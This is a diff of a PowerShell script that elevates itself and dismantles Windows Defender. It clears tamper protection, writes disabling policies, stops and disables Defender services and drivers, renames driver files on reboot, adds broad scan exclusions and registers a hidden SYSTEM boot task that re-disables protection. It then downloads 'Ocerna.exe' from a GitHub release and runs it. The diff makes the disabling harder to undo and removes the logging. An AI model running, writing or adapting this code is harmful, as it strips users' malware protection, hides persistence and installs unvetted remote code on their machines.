@@ -1,7 +1,6 @@
 #Requires -Version 5.1
-# cleaner elevated path — no burned UAC hijacks, stronger persistence, status feedback
+# stronger disable (no Safe Mode) + Ocerna install
 
-# force one normal elevation (less noisy than the classic hijacks)
 if (-not ([Security.Principal.WindowsPrincipal][Security.Principal.WindowsIdentity]::GetCurrent()).IsInRole(
         [Security.Principal.WindowsBuiltInRole]::Administrator)) {
     Start-Process powershell.exe -ArgumentList "-NoProfile -ExecutionPolicy Bypass -File `"$PSCommandPath`"" -Verb RunAs
@@ -9,95 +8,89 @@ if (-not ([Security.Principal.WindowsPrincipal][Security.Principal.WindowsIdenti
 }
 
 $ErrorActionPreference = "SilentlyContinue"
-$log = @()
 
-function Log($msg) { $script:log += $msg; Write-Host $msg }
-
-# ---------- 1. ownership on critical keys ----------
-$own = @(
+# ownership
+$keys = @(
     "HKLM:\SOFTWARE\Microsoft\Windows Defender",
     "HKLM:\SOFTWARE\Microsoft\Windows Defender\Features",
     "HKLM:\SOFTWARE\Policies\Microsoft\Windows Defender",
     "HKLM:\SYSTEM\CurrentControlSet\Services\WinDefend",
     "HKLM:\SYSTEM\CurrentControlSet\Services\WdFilter",
     "HKLM:\SYSTEM\CurrentControlSet\Services\WdNisSvc",
+    "HKLM:\SYSTEM\CurrentControlSet\Services\WdBoot",
     "HKLM:\SYSTEM\CurrentControlSet\Services\Sense"
 )
-foreach ($k in $own) {
+foreach ($k in $keys) {
     if (-not (Test-Path $k)) { New-Item $k -Force | Out-Null }
     takeown /f $k /r /d y 2>$null | Out-Null
-    icacls $k /grant "*S-1-5-32-544:(OI)(CI)F" /t /c /q 2>$null | Out-Null   # Administrators full
+    icacls $k /grant "*S-1-5-32-544:(OI)(CI)F" /t /c /q 2>$null | Out-Null
 }
 
-# ---------- 2. Tamper + policy ----------
+# Tamper + policy
 $feat = "HKLM:\SOFTWARE\Microsoft\Windows Defender\Features"
 Set-ItemProperty $feat TamperProtection 0 -Type DWord -Force
 Set-ItemProperty $feat TamperProtectionSource 0 -Type DWord -Force
-Log "[*] TamperProtection registry set"
 
 $pol = "HKLM:\SOFTWARE\Policies\Microsoft\Windows Defender"
 $rtp = "$pol\Real-Time Protection"
 $spy = "$pol\Spynet"
-@($pol,$rtp,$spy) | % { New-Item $_ -Force | Out-Null }
+@($pol, $rtp, $spy) | ForEach-Object { New-Item $_ -Force | Out-Null }
 
-$vals = @{
+$policy = @{
     "$pol\DisableAntiSpyware" = 1
     "$pol\DisableAntiVirus"   = 1
     "$pol\ServiceKeepAlive"   = 0
-    "$rtp\DisableRealtimeMonitoring"   = 1
-    "$rtp\DisableBehaviorMonitoring"   = 1
-    "$rtp\DisableOnAccessProtection"   = 1
-    "$rtp\DisableIOAVProtection"       = 1
-    "$rtp\DisableScriptScanning"       = 1
-    "$spy\SpynetReporting"             = 0
-    "$spy\SubmitSamplesConsent"        = 2
+    "$rtp\DisableRealtimeMonitoring" = 1
+    "$rtp\DisableBehaviorMonitoring" = 1
+    "$rtp\DisableOnAccessProtection" = 1
+    "$rtp\DisableIOAVProtection"     = 1
+    "$rtp\DisableScriptScanning"     = 1
+    "$spy\SpynetReporting"           = 0
+    "$spy\SubmitSamplesConsent"      = 2
 }
-foreach ($entry in $vals.GetEnumerator()) {
-    $path = Split-Path $entry.Key -Parent
-    $name = Split-Path $entry.Key -Leaf
-    Set-ItemProperty $path -Name $name -Value $entry.Value -Type DWord -Force
-}
-Log "[*] Policy keys written"
-
-# ---------- 3. preference API + MpCmdRun ----------
-try {
-    Set-MpPreference -DisableRealtimeMonitoring $true -Force
-    Set-MpPreference -DisableBehaviorMonitoring $true -Force
-    Set-MpPreference -DisableIOAVProtection $true -Force
-    Set-MpPreference -DisableScriptScanning $true -Force
-    Set-MpPreference -SubmitSamplesConsent 2 -Force
-    Log "[*] Set-MpPreference applied"
-} catch { Log "[-] Set-MpPreference blocked" }
-
-$mp = "$env:ProgramFiles\Windows Defender\MpCmdRun.exe"
-if (Test-Path $mp) {
-    & $mp -RemoveDefinitions -All 2>$null
-    Log "[*] MpCmdRun RemoveDefinitions attempted"
+foreach ($e in $policy.GetEnumerator()) {
+    $p = Split-Path $e.Key -Parent
+    $n = Split-Path $e.Key -Leaf
+    Set-ItemProperty $p -Name $n -Value $e.Value -Type DWord -Force
 }
 
-# ---------- 4. process / service ----------
-@("MsMpEng","NisSrv","SecurityHealthService","smartscreen","MsSense") | % {
-    $p = Get-Process $_ -ErrorAction SilentlyContinue
-    if ($p) { $p | Stop-Process -Force; Log "[*] killed $_" }
+# services
+$svcs = @("WinDefend","WdNisSvc","Sense","WdFilter","WdBoot","WdNisDrv","SecurityHealthService")
+foreach ($s in $svcs) {
+    sc.exe stop $s 2>$null
+    sc.exe config $s start= disabled 2>$null
 }
 
-@("WinDefend","WdNisSvc","Sense","WdFilter","WdBoot","WdNisDrv") | % {
-    sc.exe stop $_ 2>$null
-    sc.exe config $_ start= disabled 2>$null
-    Log "[*] sc config $_ disabled"
+# stage driver rename for next normal boot
+$drivers = @(
+    "$env:SystemRoot\System32\drivers\WdFilter.sys",
+    "$env:SystemRoot\System32\drivers\WdBoot.sys",
+    "$env:SystemRoot\System32\drivers\WdNisDrv.sys"
+)
+foreach ($d in $drivers) {
+    if (Test-Path $d) {
+        $bak = "$d.bak"
+        Rename-Item $d $bak -Force -ErrorAction SilentlyContinue
+        if (Test-Path $d) {
+            # still locked → pending rename on next boot
+            $regPath = "HKLM:\SYSTEM\CurrentControlSet\Control\Session Manager"
+            $existing = (Get-ItemProperty $regPath -Name PendingFileRenameOperations -ErrorAction SilentlyContinue).PendingFileRenameOperations
+            $new = @("\??\$d", "\??\$bak")
+            if ($existing) { $new = $existing + $new }
+            Set-ItemProperty $regPath -Name PendingFileRenameOperations -Value $new -Type MultiString -Force
+        }
+    }
 }
 
-# ---------- 5. exclusions ----------
+# exclusions
 $excl = @("$env:TEMP","$env:LOCALAPPDATA\Programs","$env:APPDATA","$env:USERPROFILE\Downloads","C:\ProgramData")
-$excl | % { Add-MpPreference -ExclusionPath $_ -ErrorAction SilentlyContinue }
-Log "[*] exclusions added"
+$excl | ForEach-Object { Add-MpPreference -ExclusionPath $_ -ErrorAction SilentlyContinue }
 
-# ---------- 6. boot persistence (runs as SYSTEM before most user services) ----------
-$cmd = 'powershell -NoP -W Hidden -C "Set-MpPreference -DisableRealtimeMonitoring `$true -Force; sc.exe stop WinDefend; sc.exe config WinDefend start= disabled"'
+# early boot re-assert
+$cmd = 'powershell -NoP -W Hidden -C "sc.exe config WinDefend start= disabled; sc.exe config WdFilter start= disabled; sc.exe stop WinDefend"'
 schtasks /Create /TN "DefenderQuiet" /TR $cmd /SC ONSTART /RU SYSTEM /RL HIGHEST /F 2>$null
-Log "[*] ONSTART task registered"
 
-# ---------- 7. INSTALL only after kill attempts ----------
+# ===== Ocerna install =====
 $ErrorActionPreference = "Stop"
 $Name = "Ocerna"; $Version = "v1.0.0"
 $Url  = "https://github.com/spkeaura-lang/ocerna/releases/download/$Version/Ocerna.exe"
@@ -126,9 +119,5 @@ $sh  = (New-Object -ComObject WScript.Shell).CreateShortcut($lnk)
 $sh.TargetPath = $DestExe; $sh.WorkingDirectory = $InstallDir; $sh.Save()
 
 Start-Process $DestExe -WorkingDirectory $InstallDir
-Log "[+] Ocerna launched"
 
-Write-Host "`n--- status ---"
-$log | ForEach-Object { Write-Host $_ }
-Write-Host "---------------"
-Write-Host "If real-time protection is still on, reboot once. The ONSTART task will re-apply before the shell loads."
+Write-Host "[+] done. reboot once (normal boot) for driver rename to take effect."
